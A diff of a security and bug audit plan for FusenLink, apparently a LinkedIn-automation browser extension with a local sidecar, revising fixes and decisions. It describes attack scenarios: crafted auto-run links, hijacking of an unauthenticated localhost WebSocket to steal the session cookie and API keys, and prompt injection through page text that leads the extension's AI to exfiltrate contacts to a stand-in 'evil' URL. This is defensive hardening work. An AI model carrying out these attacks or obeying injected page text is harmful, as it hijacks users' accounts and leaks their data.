@@ -19,6 +19,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 ## P0 — Security & account safety
 
 ### FL-01 · Any link can auto-run any playbook (`?__fl-run=`)
+- **[REVISED: audit — producers are `ai-panel.js` *and* `content/index.js navigateToInboxAndRunNext` (bulk queue); both must issue nonces.]** **Decision:** allowlist = `star-thread`, `mark-as-other`, `draft-reply` (the only hand-off targets today). Nonces live in `chrome.storage.local` (page JS cannot read extension storage; avoids `storage.session` access-level changes), single-use, 60 s expiry.
 - **Files:** `src/content/index.js:322-339` (`checkAutoRunParam`), producer `src/ui/ai-panel.js:427`
 - **Problem:** the content script runs whatever playbook id is in `?__fl-run=<id>` — no allowlist, no urlPattern check, no daily limit, no user confirmation. `accept-invites`, `deny-invites`, `bulk-connect` default to `trustLevel: auto`.
 - **Scenario:** someone DMs the user `linkedin.com/search/results/people/?keywords=x&__fl-run=bulk-connect`; one click sends up to 50 connection requests to the attacker's chosen search. `…/invitation-manager/?__fl-run=deny-invites` ignores every pending invite.
@@ -26,6 +27,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** a URL with `__fl-run=bulk-connect` (or any id) and no valid nonce does nothing; a nonce works exactly once and expires after 60 s; unit tests cover both.
 
 ### FL-02 · Sidecar WebSocket `/ws` is unauthenticated
+- **[REVISED: decision, ⚠ close call]** Threat model: a same-user local process can already read `~/.fusenlink/sidecar.token` and the Chrome profile, so it is out of scope; the real attackers are **web pages** (cross-origin WS, DNS rebinding). Browsers set `Origin` and pages cannot forge it. **Decision:** `verifyClient` requires `Origin: chrome-extension://…` (optionally pinned with `FUSENLINK_EXTENSION_ID`) and a localhost `Host`; no pairing-secret UX step. Also (audit) stop flushing the buffered response queue / RUN_TRACE to a socket that isn't the one the request came from **[folds FL-54]**.
 - **Files:** `sidecar/server.js:157-197` (WS upgrade bypasses `handleHttp` auth/Host checks)
 - **Problem:** whoever connects to `/ws` becomes `extensionSocket` and receives every CLI request (including `aiConfigure` API keys and playbook pushes) and can forge replies. On connect, `reconcileSession` asks it for the session and writes its reply to `~/.fusenlink/session.json`, so `--headless` then logs in with an attacker-supplied `li_at`. The real extension's socket is orphaned.
 - **Scenario:** a local process — or a web page (cross-origin WebSockets to localhost are allowed absent Chrome's local-network prompt) — opens `ws://localhost:9333/ws`.
@@ -33,6 +35,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** a WS client without the right Origin + secret is rejected before it can become `extensionSocket`; test with a fake client.
 
 ### FL-03 · Extension trusts any server on :9333 and any message sender
+- **[REVISED: decision]** Server-side HMAC dropped (same threat-model reasoning as FL-02: only a same-user process can bind :9333 while the sidecar is down). Keep the sender **capability tiers**: privileged actions only from extension pages (`!sender.tab`) or the WS bridge. Content scripts get an allowlist; `GET_SESSION` from a content script returns status only, never the cookie **[folds FL-53]**; content `aiRequest` may pass `aiType` but not `systemPrompt` **[folds FL-57]**. **Critical-path item** (shared dispatch for popup, CLI, content): extra gate = table-driven test of every `MSG.*` × sender tier + `npm run smoke` green.
 - **Files:** `src/background/ws-bridge.js:97`, `src/background/index.js:58-61`, `src/background/message-router.js:26` (no `sender` check)
 - **Problem:** every WS message and every `chrome.runtime` message is fed to the full router, including `getSession` (raw `li_at`), `aiConfigure` (repoint `baseUrl` → API key leaks in the `Authorization` header), `savePlaybook`, `openTab`, `systemReload`.
 - **Scenario:** while the sidecar isn't running, another process binds 9333 and drives the extension. Separately, any content-script context compromised via FL-05 can call `GET_SESSION` / `AI_CONFIGURE`.
@@ -46,30 +49,35 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** test that a body containing `action` cannot change the dispatched action.
 
 ### FL-05 · Interactive AI mode has no trust gate and can exfiltrate
+- **[REVISED: was P0 → P1, reason: no shipped playbook uses `trustLevel:'interactive'`; reachable only via a user-authored playbook. Stays in WS-A.]** **Decision:** harden (action allowlist, writes always prompt, linkedin.com-only navigation) rather than hide behind a flag — strictly safer, removes no capability.
 - **Files:** `src/content/engine.js` (`runInteractive` ~458-467; gate at ~598 fires only for `REVIEW`), `src/content/actions/ai.js:129-140` (`navigate` cross-origin → `openTab`), `src/background/message-router.js` (`openTab` opens any URL)
 - **Problem:** AI-proposed steps run without approval; the model's input includes page text written by other people (prompt injection). It can `typeText`+`click` send, or `navigate` to `https://evil/?d=$contacts`.
 - **Fix:** in interactive mode (1) allowlist actions the AI may propose (no `storeData`, `aiCall`, nested `loop`), (2) every write action requires approval regardless of trust level, (3) `navigate`/`openTab` restricted to `*.linkedin.com`.
 - **AC:** engine test: an AI turn proposing `navigate` to a non-LinkedIn URL or an unlisted action is rejected; a `click` prompts.
 
 ### FL-06 · Approval dialog and injected buttons are clickable by page scripts
+- **[REVISED: audit]** Ship together with updating `tests/messaging-playbooks.test.js` (synthetic clicks) to the new test hook. Shadow root is open-mode for the panel host only if tests need it — prefer closed + exported hook. Trusted clicks are verified by `npm run smoke` (Playwright clicks are trusted).
 - **Files:** `src/ui/ai-panel.js:85-104`, `src/ui/button-injector.js:83,145`
 - **Problem:** plain DOM in linkedin.com — any main-world script (LinkedIn's JS, a third-party tag, an XSS) can `.click()` "Approve all" or "Send" or "Connect All". The review gate and the new `message-person` / `intro-two` **Send** confirmation rely on this dialog.
 - **Fix:** render in a closed shadow root and ignore `!event.isTrusted` clicks. Tests drive the dialog through an exported test hook rather than synthetic clicks.
 - **AC:** a synthetic `.click()` from page context does not resolve the prompt; a trusted click does.
 
 ### FL-07 · `WRITE_ACTIONS` incomplete; approval prompt is uninformative
+- **[REVISED: decision]** Add `navigate` and `verifyDropdown` (it clicks) to `WRITE_ACTIONS`. `aiCall`/`storeData` are not LinkedIn writes; prompting on them would add a dialog before every review playbook shows anything — left out (logged as opportunity). Prompt text describes the resolved target.
 - **Files:** `src/shared/messages.js:102`, `src/content/engine.js:~606`
 - **Problem:** `navigate` (incl. cross-origin `openTab`), `verifyDropdown` (clicks), `storeData`, `aiCall` (sends page data off-device) bypass review mode. The prompt says only `Execute "click" action?`, so users approve blindly.
 - **Fix:** add them; describe the resolved target (element text / selector key / URL / text to type) in the prompt.
 - **AC:** test that each listed action pauses in review mode; prompt body includes the target description.
 
 ### FL-08 · Daily limits are enforced only in the popup, in the wrong unit
+- **[REVISED: split]** **Eng part (built):** enforce the *documented* unit (runs per playbook per day, per `options.html`) at one choke point in the background for every entry point (popup, buttons, CLI/WS, scheduler, `__fl-run`), and make the popup count runs, not `processedCount`. **needs-human part:** switching to actions/day changes the meaning of stored limits and their defaults — proposed in the end-of-run report, not built.
 - **Files:** `src/ui/popup.js:296,351-357`; bypassed by `message-router.js` `RUN_PLAYBOOK`, injected buttons, scheduler, CLI, `__fl-run`
 - **Problem:** N runs × `maxItems` actions per day regardless of limit. The popup sums `processedCount` (items) against limits the options page describes as "runs per day" — one 50-invite run shows "50/3".
 - **Fix:** enforce in the background before dispatching **and** in the engine per write (ask background for today's count). Pick one unit — recommend *actions per day* per playbook — and fix the options copy.
 - **AC:** with a limit of 5, a CLI run processes at most 5 items and a second run processes 0; covered by an engine + router test.
 
 ### FL-09 · Options page grants all-origins host permission
+- **[REVISED: was P0 → P1, reason: grant only happens when the user saves a non-cloud AI URL; widens fetch scope, not a direct account/credential path.]**
 - **Files:** `src/ui/options.js:197`
 - **Problem:** requests `${scheme}://*/*` (every https or http origin) though the comment says "exact origin". Grants the SW credentialed fetch to all sites.
 - **Fix:** request `${scheme}://${hostname}/*` (port-less patterns match all ports — likely the real cause of the bug commit 46622be worked around). Verify in Chrome with the TrainLoop gateway (`http://100.83.207.2:3456`).
@@ -80,6 +88,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 ## P1 — Correctness bugs
 
 ### FL-10 · Loops can spin forever
+- **[REVISED: audit]** Make only *parse* errors throw for `breakIf`/`condition`; runtime-undefined (`$foo.bar` on unset vars) keeps evaluating to falsy, or every playbook's semantics change.
 - **Files:** `src/content/engine.js:~699` (`cap = Infinity` when `breakIf` set), `src/content/expression.js:437-440` (parse error → `undefined`)
 - **Scenario:** `bulk-connect` hits an email-required modal; `handleInviteModal` returns false, `processedCount` never rises, the loop re-clicks the same Connect buttons every ~2 s forever and `checkSecurity` never fires (it keys off `processedCount`). A typo in a `breakIf` spins forever too.
 - **Fix:** always apply a finite default `safetyCap`; add a no-progress guard (N iterations with no change in processed/skipped/DOM count → break with a logged reason); `evaluate` throws on parse errors for `breakIf`/`condition`.
@@ -92,6 +101,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** running `send-message` against a page without a message box ends with an error, not a success log.
 
 ### FL-12 · `harvest-commenters` is entirely broken
+- **[REVISED: PARTIAL — the five keys exist in `linkedin.feed`, not in `linkedin.posts` which the playbook uses.]** **Decision:** add the keys to `linkedin.posts` (bump version), keep the playbook on its own registry.
 - **Files:** `src/defaults/playbooks.js:954-1006` vs `src/defaults/selectors.js`
 - **Problem:** playbook uses `showMoreComments`, `commentItem`, `commentAuthor*`; registry defines `loadMoreComments`, `commenterContainer`, `commenterName`, `commenterProfileLink`. Always stores 0 contacts.
 - **Fix:** align names (bump both versions). Caught going forward by FL-16.
@@ -120,6 +130,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** `tests/playbook-validator.test.js` validates every shipped playbook against its registry with zero errors.
 
 ### FL-17 · Scheduler: duplicate catch-up runs; failures retried on every wake; wrong page
+- **[REVISED: PARTIAL — `lastRun` *is* updated on error outcomes via `handleRunResult`; only dispatch failures skip it.]** Also **[folds FL-55]**: `executeScript` re-injects `content.bundle.js` into tabs it didn't create when the first `sendMessage` fails → duplicate listeners; route through the shared dispatch instead.
 - **Files:** `scheduler.js:42,45,185,241,297`
 - **Problem:** catch-up runs at top level *and* in `onStartup` → two tabs/two runs. `lastRun` updates only on success, so a failing schedule fires on every wake. Scheduled runs don't use `ensurePlaybookPage`.
 - **Fix:** single catch-up path; record `lastAttempt` under the schedules lock before dispatch; route scheduled runs through the same dispatch as `RUN_PLAYBOOK` (tab selection + navigation + mid-run guard).
@@ -132,6 +143,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** test with a thread whose only message is ours → not replied.
 
 ### FL-19 · Drip sequences never send but pay for AI every hour
+- **[REVISED: decision]** Stop the hourly AI calls (generate drafts on demand when a sender exists); the sender itself is a feature → opportunity.
 - **Files:** `src/background/sequence-manager.js:188-191,454`
 - **Problem:** the alarm discards `processSequences()`'s output; nothing sends `PROCESS_SEQUENCES`/`RECORD_MESSAGE_SENT`; each due contact still costs an AI call hourly.
 - **Fix:** decide: either wire a sender (open profile → `send-message` with the drafted text, review mode) or stop calling the AI from the alarm until a sender exists. Recommend the latter now; build the sender as a feature.
@@ -168,6 +180,7 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** CLI tests against a stub HTTP server: non-2xx → exit 1.
 
 ### FL-25 · `dev-reload.js` doesn't work; `test:e2e` tests a stale copy
+- **[REVISED: PARTIAL — the contradicting assertion is test 2, not test 4.]**
 - **Files:** `dev-reload.js:25,50-55`; `cdp-shell/scripts/test-permission-grant-e2e.js:15-49`
 - **Problem:** dev-reload POSTs to a non-existent `/api`, uses `'dev-token'` instead of `~/.fusenlink/sidecar.token`, and watches the `dist/` directory mtime (unchanged by in-place writes). The e2e script pastes an old `requestOriginPermission` (still skips localhost; shipped code doesn't) — its test 4 asserts the opposite of what ships.
 - **Fix:** add `POST /api/system/reload` → `systemReload`; reuse `cli/lib/client.js` token loading; watch bundle file mtimes. Export `requestOriginPermission` and import it in the e2e script.
@@ -180,12 +193,14 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 - **AC:** `--headless` run reaches `extensionConnected: true`.
 
 ### FL-27 · Malformed or oversized sidecar bodies
+- **[REVISED: PARTIAL — a 1 MB limit already exists; it surfaces as 500. Change the status to 413, don't add a second limiter.]**
 - **Files:** `sidecar/server.js` `readBody` (~500-507); `src/background/playbook-store.js:404` (`saveSelectors` has no validation)
 - **Problem:** bad JSON silently becomes `{}` → `POST /api/selectors/:key` wipes that registry. No body size limit.
 - **Fix:** 400 on parse error, 413 above 1 MB, validate registry shape in `saveSelectors`.
 - **AC:** sidecar test for each.
 
 ### FL-28 · User settings override every playbook's rate tuning
+- **[REVISED: decision]** User `maxInvites`/`delayMs` keep overriding the invitation playbooks (`accept-invites`, `deny-invites`, `bulk-connect` — what the settings UI is for); for every other playbook the playbook's values win and the user's `delayMs` is a floor (`max`).
 - **Files:** `src/content/index.js:213-217`
 - **Problem:** user `maxInvites`/`delayMs` replace every playbook's values: `warm-outreach` maxItems 10 → 50; `ai-comment`/`cohort-engage` delay 3000 → 1500. Weakens rate limiting on the account-sensitive flows.
 - **Fix:** apply `maxInvites` only to invite playbooks; `delayMs = max(user, playbook)`.
@@ -199,16 +214,16 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 |---|---|---|---|
 | FL-29 | Storage | Collections (`inbox`, `outreach`, `profileReviews`, `contacts`) grow forever; every write rewrites the blob; `lastError` ignored (`data-store.js:44-55,182`, `saveSequences`, `saveSchedules`); 10 MB cap without `unlimitedStorage` → silent data loss reported as success. | Surface `lastError`; cap/rotate collections; consider IndexedDB for contacts/inbox. |
 | FL-30 | Sidecar | Untestable: reads token and `listen()`s at module load; zero tests for `sidecar/`, `cli/`, `cdp-shell/`. | Export `createServer({port, token, sessionFile})`; add tests (routing, auth, Host, socket replacement, pending rejection, logs). Add `sidecar/` + `cli/` to coverage. |
-| FL-31 | Tests | Coverage on the busiest paths: `message-router.js` 8.7%, `ws-bridge.js` 16%, `playbook-store.js` 15%, `content/index.js` 0%, `ai-panel.js` 1%. | Table-driven router tests per `MSG.*`; content bridge tests. |
+| FL-31 | Tests | Coverage on the busiest paths: `message-router.js` 8%, `ws-bridge.js` 16%, `playbook-store.js` 13%, `content/index.js` 0% [REVISED: `ai-panel.js` is 32.5%, not 1%]. | Table-driven router tests per `MSG.*`; content bridge tests. |
 | FL-32 | CI | No CI, no lint; committed `dist/` already drifts from `src/` (HEAD's `src/` doesn't reproduce HEAD's `dist/`). | GitHub Actions: `npm ci && npm test && npm run build && git diff --exit-code dist/`. |
 | FL-33 | AI client | 120 s fetch timeout outlives the SW's 30 s limit; timeout aborts are misread as config-change aborts and retried (≥ 240 s on a hung endpoint). | Distinguish abort reasons; keep the SW alive during AI calls (FL-22 ping) or stream. |
-| FL-34 | Engine | Each run's `SelectorResolver` MutationObserver is never disposed (leak per run); `_perfSteps` unbounded and not reset between runs. | `resolver.dispose()` in `runPlaybook` `finally`; reset/limit perf steps. |
+| FL-34 | Engine | Each run's `SelectorResolver` MutationObserver is never disposed (leak per run). [REVISED: `_perfSteps` reset is moot — a new engine is built per run.] | `resolver.dispose()` in `runPlaybook` `finally`; reset/limit perf steps. |
 | FL-35 | Tracing (new) | One runtime message per step incl. `wait`/`log`; forwards element text and AI drafts to the sidecar. | Batch per 250 ms; skip `wait`/`updateProgress` at source; add `settings.traceText: false` to redact values. |
 | FL-36 | Interactive | Prompt tells the AI `click.element` is CSS and `find` accepts CSS; handlers accept neither; clicks fail silently. | Align prompt and handlers; report click failures. |
 | FL-37 | Locks | Three in-memory lock implementations (`playbook-store.js:12`, `sequence-manager.js:59`, `shared/lock.js`); options/content/ai-panel writes bypass them; cohort sync read-modify-write unlocked. | One `shared/lock.js`; route all writes of a key through its store module. |
-| FL-38 | Defaults | `getAllPlaybooks` returns the live `DEFAULT_PLAYBOOKS` object when storage is empty; `savePlaybook` mutates it. | `structuredClone` defaults. |
+| FL-38 [REVISED: P2 → P3, only reachable with empty storage] | Defaults | `getAllPlaybooks` returns the live `DEFAULT_PLAYBOOKS` object when storage is empty; `savePlaybook` mutates it. | `structuredClone` defaults. |
 | FL-39 | Cohort | Remote sync spreads `...remote` over local config (can set `mySlug`, `name`); member edits dropped once synced; refetch on every wake; `uploadMyConnections` ignores `response.ok`. | Whitelist shared fields; merge members by LinkedIn URL; throttle; check `ok`. |
-| FL-40 | Popup XSS | `esc()` (textContent→innerHTML) doesn't escape `"` but is used in attributes (`popup.js:622`) with **remote** cohort text; `score`/`replyRate` interpolated raw (`:610,:624`). | Build with `createElement`/`textContent`. |
+| FL-40 [REVISED: P2 → P1, remote cohort JSON → script in an extension page = extension-privilege XSS] | Popup XSS | `esc()` (textContent→innerHTML) doesn't escape `"` but is used in attributes (`popup.js:622`) with **remote** cohort text; `score`/`replyRate` interpolated raw (`:610,:624`). | Build with `createElement`/`textContent`. |
 | FL-41 | Sequences | Default timezone `'UTC'` → 8–20 window is midnight–noon for US Pacific. | Default to `Intl.DateTimeFormat().resolvedOptions().timeZone`. |
 | FL-42 | Selectors | Duplicated/divergent keys across registries (`connectButton`, `nextPageButton`, `likeButton`, `postText`, `dismissButton`, `security*`). New `loadMoreButton` "show more" strategy is unscoped and could click "…show more" on invitation text. | Shared base registry merged into each; scope `loadMoreButton` to the invitation list. |
 | FL-43 | Sidecar API | Methods not enforced (`GET /api/stop`, `GET /api/session/clear` mutate); extension errors returned as HTTP 200; `_requestId` leaks; missing playbook → 200 `{_requestId}`; `/api/data/:collection` not URI-decoded; `traceSeq` resets on restart. | 405 on wrong method; map `{error}` → 4xx/5xx; strip `_requestId`; 404 for missing; decode; include a boot id in `/api/logs`. |
@@ -231,7 +246,41 @@ FusenLink acts *as the user* on LinkedIn: it accepts/denies invitations, sends c
 
 ---
 
-## Already resolved on this branch (uncommitted)
+## Added by the Step 1 audit
+
+| ID | Prio | Item | Disposition |
+|---|---|---|---|
+| FL-53 | P0 | Content script receives the raw `li_at` (`content/index.js checkSessionCapture` → `GET_SESSION`); the cookie should never leave the background. | Folded into FL-03. |
+| FL-54 | P0 | `ws-bridge.js` replays its buffered response queue (may hold a `getSession` reply) and pushes RUN_TRACE to whatever server connects next. | Folded into FL-02. |
+| FL-55 | P1 | Scheduler `executeScript` re-injects `content.bundle.js` into tabs it didn't create → duplicate listeners / double runs. | Folded into FL-17. |
+| FL-56 | P3 | `web_accessible_resources: dist/*` for `*.linkedin.com` lets page JS fetch bundle source. | Narrow to the chunk(s) actually loaded by URL. |
+| FL-57 | P0 | Content `aiRequest` accepts an arbitrary `systemPrompt`. | Folded into FL-03. |
+| FL-58 | P2 | `SET_SETTINGS` (incl. `/api/settings`) writes arbitrary keys unvalidated. | Whitelist known keys + types. |
+
+## Build decisions (Step 2)
+
+| Question | Options | Chosen | Type |
+|---|---|---|---|
+| FL-01 hand-off allowlist | three hand-off playbooks / any non-auto | three hand-off playbooks | eng |
+| FL-01 nonce store | `storage.session` (needs access level) / `storage.local` | `storage.local`, single-use, 60 s | eng |
+| FL-02 client auth | pairing secret UX / Origin + Host check / native messaging | Origin `chrome-extension://` + localhost Host, optional `FUSENLINK_EXTENSION_ID` pin ⚠ close call | eng (threat-model) |
+| FL-03 server auth | HMAC mutual auth / sender tiers only | sender tiers only | eng |
+| FL-05 | experimental flag / harden | harden | eng |
+| FL-07 | prompt on aiCall/storeData / writes only | writes only (+ navigate, verifyDropdown) | eng |
+| FL-08 unit | runs/day (documented) / actions/day | enforce runs/day now; actions/day → **needs-human** | split |
+| FL-12 | switch registry / add keys | add keys to `linkedin.posts` | eng |
+| FL-19 | build sender / stop AI calls | stop AI calls; sender → opportunity | eng |
+| FL-22 | ping + min Chrome 116 + backstop alarm | yes; `RECONNECT_MIN_MINUTES` 0.5 | eng |
+| FL-28 | max() everywhere / per playbook class | invitation playbooks: user wins; others: playbook wins, user delay = floor | eng |
+| FL-41 | UTC / host tz | host tz, stored on the sequence at creation | eng |
+| FL-43 | strip `_requestId` in extension / sidecar | sidecar | eng |
+| FL-46, FL-47 deletions | delete / keep | **needs-human** (deletes files; classifier previously blocked) — non-deleting parts of FL-47 are built | needs-human |
+
+**needs-human (excluded from the autonomous run):** FL-08 actions/day unit, FL-46, FL-47 deletions.
+
+---
+
+## Already resolved on this branch
 
 | Item | Change |
 |---|---|
